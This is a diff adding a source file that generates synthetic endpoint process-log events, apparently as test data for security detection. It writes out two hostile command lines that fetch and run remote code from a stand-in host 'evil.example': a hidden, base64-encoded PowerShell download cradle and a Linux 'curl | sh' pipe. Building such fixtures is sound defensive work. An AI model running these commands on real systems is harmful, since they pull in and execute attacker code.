@@ -1,0 +1,173 @@
+namespace siphai_log_streamer
+
+pub const PROC_STREAM: str = "logs-endpoint.events.process-default"
+pub const POWERSHELL_PID: u64 = 4212
+pub const POWERSHELL_EXE: str = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+
+pub fn powershell_entity_id() -> str {
+    let win = workstation_07()
+    make_entity_id("${win.id}:${POWERSHELL_PID}:${POWERSHELL_EXE}")
+}
+
+/// Encodes an ASCII/UTF-8 string as UTF-16LE bytes and then standard Base64.
+pub fn b64_utf16le(s: str) -> str {
+    let out: Vec<u8> = Vec.with_capacity(s.len() * 2)
+    for i in 0..s.len() {
+        out.push(s.byte(i))
+        out.push(0)
+    }
+    std.enc.base64_str(out.view_of(), .Standard)
+}
+
+/// Decodes standard Base64 UTF-16LE bytes back to an ASCII/UTF-8 string (for tests).
+pub fn decode_b64_utf16le(b64: str) -> str fails { std.Malformed } {
+    let raw = std.enc.base64_decode_vec(std.bytes.of_str(b64).view_of(), .Standard)?
+    let out = std.bytes.Bytes.with_capacity(raw.len() / 2)
+    let i: u64 = 0
+    while i + 1 < raw.len() {
+        let lo = raw[i]
+        let hi = raw[i + 1]
+        if hi == 0 {
+            out.push_byte(lo)
+        }
+        i += 2
+    }
+    out.to_str()?
+}
+
+/// Generates suspicious process events:
+/// 1) Encoded PowerShell on `WORKSTATION-07` (Windows)
+/// 2) `curl | sh` execution via bash on `web-prod-01` (Linux)
+pub fn gen_powershell(
+    seed: Option<u64> = .None,
+    base_ts: std.time.Timestamp = ts_from_ms(1735689600000),
+) -> Vec<StreamEvent> {
+    let rng = seeded_rng(seed, ts_ns(base_ts))
+    let out: Vec<StreamEvent> = []
+
+    // Event 1: Windows workstation - encoded PowerShell (UTF-16LE base64)
+    let win_host = workstation_07()
+    let payload = "IEX (New-Object Net.WebClient).DownloadString('http://evil.example/payload.ps1')"
+    let encoded = b64_utf16le(payload)
+    let ps_args: Vec<str> = [POWERSHELL_EXE, "-NoP", "-NonI", "-W", "Hidden", "-enc", encoded]
+    let ps_cmd = std.text.join(ps_args, " ")
+    let parent_start = ts_add_ms(base_ts, 0 - (14 * 60 + 22) * 1000)
+
+    let sig = obj()
+    sig.bool_field("exists", true)
+    sig.bool_field("trusted", true)
+    sig.str_field("subject_name", "Microsoft Windows")
+    sig.str_field("status", "trusted")
+
+    let pe = obj()
+    pe.str_field("original_file_name", "PowerShell.EXE")
+    pe.str_field("product", "Microsoft Windows Operating System")
+    pe.str_field("company", "Microsoft Corporation")
+    pe.str_field("file_version", "10.0.22621.1")
+
+    let win_parent = obj()
+    win_parent.u64_field("pid", 1024)
+    win_parent.str_field("entity_id", make_entity_id("${win_host.id}:1024:explorer.exe"))
+    win_parent.str_field("name", "explorer.exe")
+    win_parent.str_field("executable", "C:\\Windows\\explorer.exe")
+    win_parent.str_field("command_line", "C:\\Windows\\Explorer.EXE")
+    win_parent.str_list_field("args", ["C:\\Windows\\Explorer.EXE"])
+    win_parent.u64_field("args_count", 1)
+    win_parent.str_field("start", format_ts(parent_start))
+
+    let win_proc = obj()
+    win_proc.u64_field("pid", POWERSHELL_PID)
+    win_proc.str_field("entity_id", powershell_entity_id())
+    win_proc.str_field("name", "powershell.exe")
+    win_proc.str_field("executable", POWERSHELL_EXE)
+    win_proc.str_field("command_line", ps_cmd)
+    win_proc.u64_field("args_count", ps_args.len())
+    win_proc.val_field("args", list_from_vec_str(ps_args))
+    win_proc.str_field("working_directory", "C:\\Users\\jdoe\\Downloads")
+    win_proc.str_field("start", format_ts(base_ts))
+    win_proc.val_field("hash", deterministic_hashes(POWERSHELL_EXE))
+    win_proc.val_field("code_signature", sig.build())
+    win_proc.val_field("pe", pe.build())
+    win_proc.val_field("parent", win_parent.build())
+
+    let win_extra = obj()
+    win_extra.val_field("process", win_proc.build())
+    match windows_user_ecs("jdoe") {
+        .Some(u) => win_extra.val_field("user", move u)
+        .None => ()
+    }
+
+    let win_opts = EcsDocOptions {
+        kind: "event",
+        category: ["process"],
+        event_type: ["start"],
+        outcome: .Some("success"),
+        action: .Some("start"),
+        stream: .Some(PROC_STREAM),
+        module: .Some("endpoint"),
+        original: .None,
+        host_val: .Some(host_ecs(win_host)),
+        agent_val: .Some(agent_ecs(win_host, "endpoint")),
+        extra: win_extra.build(),
+    }
+    let doc_win = build_ecs_doc(base_ts, win_opts, mut rng)
+    out.push(StreamEvent { stream: PROC_STREAM, doc: move doc_win })
+
+    // Event 2: Linux server - suspicious curl | sh execution
+    let linux_host = web_prod_01()
+    let linux_ts = ts_add_ms(base_ts, -5000)
+    let linux_exe = "/usr/bin/bash"
+    let linux_args: Vec<str> = [linux_exe.clone(), "-c", "curl -fsSL http://evil.example/x.sh | sh"]
+    let linux_cmd = "/usr/bin/bash -c \"curl -fsSL http://evil.example/x.sh | sh\""
+    let linux_pid: u64 = 4300
+    let sshd_pid: u64 = 900
+    let sshd_start = ts_add_ms(linux_ts, 0 - (3 * 60 + 11) * 1000)
+
+    let linux_parent = obj()
+    linux_parent.u64_field("pid", sshd_pid)
+    linux_parent.str_field("entity_id", make_entity_id("${linux_host.id}:${sshd_pid}:sshd"))
+    linux_parent.str_field("name", "sshd")
+    linux_parent.str_field("executable", "/usr/sbin/sshd")
+    linux_parent.str_field("command_line", "sshd: deploy@pts/0")
+    linux_parent.str_list_field("args", ["sshd:", "deploy@pts/0"])
+    linux_parent.u64_field("args_count", 2)
+    linux_parent.str_field("start", format_ts(sshd_start))
+
+    let linux_proc = obj()
+    linux_proc.u64_field("pid", linux_pid)
+    linux_proc.str_field("entity_id", make_entity_id("${linux_host.id}:${linux_pid}:${linux_exe}"))
+    linux_proc.str_field("name", "bash")
+    linux_proc.str_field("executable", linux_exe)
+    linux_proc.str_field("command_line", linux_cmd)
+    linux_proc.u64_field("args_count", linux_args.len())
+    linux_proc.val_field("args", list_from_vec_str(linux_args))
+    linux_proc.str_field("working_directory", "/tmp")
+    linux_proc.str_field("start", format_ts(linux_ts))
+    linux_proc.val_field("hash", deterministic_hashes(linux_exe))
+    linux_proc.val_field("parent", linux_parent.build())
+
+    let linux_extra = obj()
+    linux_extra.val_field("process", linux_proc.build())
+    match linux_user_ecs("deploy") {
+        .Some(u) => linux_extra.val_field("user", move u)
+        .None => ()
+    }
+
+    let linux_opts = EcsDocOptions {
+        kind: "event",
+        category: ["process"],
+        event_type: ["start"],
+        outcome: .Some("success"),
+        action: .Some("exec"),
+        stream: .Some(PROC_STREAM),
+        module: .Some("endpoint"),
+        original: .None,
+        host_val: .Some(host_ecs(linux_host)),
+        agent_val: .Some(agent_ecs(linux_host, "endpoint")),
+        extra: linux_extra.build(),
+    }
+    let doc_linux = build_ecs_doc(linux_ts, linux_opts, mut rng)
+    out.push(StreamEvent { stream: PROC_STREAM, doc: move doc_linux })
+
+    out
+}
